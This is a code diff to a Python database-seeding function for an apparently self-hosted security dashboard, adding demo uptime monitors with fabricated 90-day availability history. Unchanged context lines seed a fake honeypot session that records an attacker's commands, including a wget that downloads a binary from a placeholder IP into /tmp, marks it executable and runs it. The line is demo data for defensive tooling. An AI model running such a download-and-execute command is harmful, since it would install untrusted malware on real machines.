@@ -195,7 +195,8 @@ def seed(data_dir: Path) -> None:
     from .db import init_engine, session_scope
     from .engine import _summary_facts
     from .models import (AIIncident, AIPendingAction, AuditLog, DiscoveredDevice, Finding, HealthSample, HoneypotSession, Host, Job,
-                         NotificationChannel, Scan, Setting, ThreatIP, User, Vulnerability, utcnow)
+                         Monitor, MonitorDaily, MonitorResult, NotificationChannel, Scan, Setting, ThreatIP, User, Vulnerability,
+                         utcnow)
     from .notify import encrypt_config
     from .scanner import checks as checks_mod
     from .scanner.scoring import category_scores, grade, health_status, score
@@ -278,6 +279,31 @@ def seed(data_dir: Path) -> None:
                                    commands=["uname -a; nproc; cat /proc/cpuinfo | grep name | wc -l",
                                              "cd /tmp; wget http://192.0.2.66/bins/x86.bin; chmod +x x86.bin; ./x86.bin ssh.x86"] if got_in else [],
                                    urls=["http://192.0.2.66/bins/x86.bin"] if got_in else []))
+    # ---- uptime monitors (90 days of daily totals + the last day of checks) ----
+    mons = [("Shop website", "http", "https://shop.example.com/", True, 0.9995, 180, True),
+            ("Customer API", "http", "https://api.example.com/health", True, 0.998, 95, True),
+            ("Minecraft server", "tcp", "play.example.com:25565", True, 0.993, 28, True),
+            ("Legacy CRM", "http", "https://crm.example.com/login", False, 0.97, 640, False),
+            ("Mail server", "tcp", "mail.example.com:465", False, 1.0, 41, True)]
+    with session_scope() as db:
+        for name, kind, target, public, avail, ms, up in mons:
+            m = Monitor(name=name, kind=kind, target=target, public=public, interval_s=60, status="up" if up else "down",
+                        last_check=now - timedelta(seconds=rnd.randint(5, 55)), last_change=now - timedelta(days=rnd.randint(2, 30)) if up else now - timedelta(minutes=17),
+                        last_latency_ms=None if not up else int(ms * rnd.uniform(0.8, 1.3)), last_error="" if up else "HTTP 502",
+                        cert_days_left=(None if kind == "tcp" else rnd.choice([61, 74, 12, 88])))
+            db.add(m)
+            db.flush()
+            for dd in range(90):
+                day = (now - timedelta(days=dd)).strftime("%Y-%m-%d")
+                bad = 0 if rnd.random() < 0.8 else int(1440 * (1 - avail) * rnd.uniform(2, 12))
+                db.add(MonitorDaily(monitor_id=m.id, day=day, checks=1440, ok=1440 - min(bad, 1440), latency_sum=ms * 1440, latency_n=1440))
+            for i in range(0, 1440, 10):
+                ts = now - timedelta(minutes=i)
+                ok = up or i > 17
+                db.add(MonitorResult(monitor_id=m.id, ts=ts, ok=ok, latency_ms=int(ms * rnd.uniform(0.7, 1.6)) if ok else None,
+                                     code=200 if ok and kind == "http" else (502 if kind == "http" else None), error="" if ok else "HTTP 502"))
+    with session_scope() as db:
+        set_settings(db, {"status_page_enabled": True, "status_page_title": "Example Corp status"})
     # ---- scans, findings, vulnerabilities ----
     for s in specs:
         hid = ids[s["name"]]
